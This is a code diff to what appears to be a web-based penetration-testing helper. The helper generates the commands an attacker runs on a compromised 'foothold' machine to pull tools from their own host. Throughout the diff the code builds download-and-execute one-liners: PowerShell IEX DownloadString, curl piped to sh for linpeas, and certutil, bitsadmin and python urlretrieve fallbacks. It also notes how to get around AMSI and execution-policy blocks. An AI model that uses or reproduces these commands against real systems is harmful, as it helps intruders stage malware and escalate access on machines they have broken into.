@@ -237,7 +237,7 @@
     const isWin = os === "windows";
     const win = isWin;
     const url = (name) => `http://${atk}:${port}/${name}`;
-    const path = (name) => isWin ? winPath(dir, name) : nixPath(dir, name);
+    const path = (name) => isWin ? winPath(dir, name.replace(/\//g, "\\")) : nixPath(dir, name.replace(/\\/g, "/"));
     const active = tools.filter((t) => t.os === os && t.n.trim() && t.inc);
 
     let html = "";
@@ -261,12 +261,17 @@
       const one = win
         ? `IEX (New-Object Net.WebClient).DownloadString('${url("script.ps1")}')`
         : `curl -sSL ${url("linpeas.sh")} | sh`;
+      const winFallback = active.map((t) => [
+        `certutil -urlcache -f "${url(t.n)}" "${path(t.n)}"`,
+        `bitsadmin /transfer j "${url(t.n)}" "${path(t.n)}"`,
+        `powershell -c "(New-Object Net.WebClient).DownloadFile('${url(t.n)}','${path(t.n)}')"`
+      ].join("\n")).join("\n");
+      const nixFallback = active.map((t) =>
+        `python3 -c "import urllib.request as u;u.urlretrieve('${url(t.n)}','${path(t.n)}')"  # ${t.n}`).join("\n");
       html += `<section class="step"><h2>2. Download tools to target (${esc(os)})</h2>${copyBtn(body)}<pre class="cmd">${esc(body)}</pre>
         <p class="hint">${win ? "PowerShell: <code>IEX</code>/<code>Invoke-WebRequest</code>." : "Linux: <code>curl</code> + chmod."} Run in the shell on the foothold.</p>
-        ${win ? `<div class="warn">If <code>Invoke-WebRequest</code> is blocked by AMSI/exec policy, fallback:<pre class="cmd">certutil -urlcache -f "${url("TOOL.exe")}" "${esc(path("TOOL.exe"))}"
-bitsadmin /transfer j "${url("TOOL.exe")}" "${esc(path("TOOL.exe"))}"
-IEX (New-Object Net.WebClient).DownloadFile('${url("TOOL.exe")}','${esc(path("TOOL.exe"))}')</pre></div>`
-              : `<p class="hint">No curl/wget? <code>python3 -c "import urllib.request;urllib.request.urlretrieve('${url("TOOL")}','${esc(path("TOOL"))}')"</code>, or <code>wget</code>, or bash <code>/dev/tcp</code>.</p>`}
+        ${win ? `<div class="warn">If <code>Invoke-WebRequest</code> is blocked by AMSI/exec policy, use these per-tool fallbacks instead:<pre class="cmd">${esc(winFallback)}</pre></div>`
+              : `<div class="warn">No <code>curl</code>? Per-tool fallbacks:<pre class="cmd">${esc(nixFallback)}</pre></div>`}
       </section>`;
     }
 
